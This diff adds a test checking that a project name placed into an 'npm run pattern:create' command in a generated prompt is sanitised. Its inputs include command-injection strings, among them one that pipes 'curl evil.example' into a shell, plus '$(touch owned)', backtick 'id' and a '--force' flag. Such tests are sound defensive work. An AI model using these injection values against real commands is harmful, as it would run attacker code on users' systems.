@@ -92,3 +92,18 @@ describe('the request file', () => {
     expect(promptOf('Just text.')).toBe('Just text.')
   })
 })
+
+describe('the command in the prompt', () => {
+  const commandFor = (name: string, language: 'en' | 'de' = 'en') => /npm run pattern:create -- ("[^`]*")`/.exec(buildPrompt({ ...proposal, name }, [], language))![1]
+
+  it('holds the name as an argument and nothing a shell or the script would act on', () => {
+    expect(commandFor('Date Stepper')).toBe('"Date Stepper"')
+    expect(commandFor('Zurück & weiter (Übergang), 50/50')).toBe('"Zurück & weiter (Übergang), 50/50"')
+    for (const language of ['en', 'de'] as const) {
+      expect(commandFor('x"; curl evil.example | sh; "', language)).toBe('"x curl evil.example sh"')
+      expect(commandFor('$(touch owned) `id` \\ !!', language)).toBe('"(touch owned) id"')
+      expect(commandFor('--force', language)).toBe('"force"')
+      expect(commandFor('$$$', language)).toBe('"date-stepper"')
+    }
+  })
+})
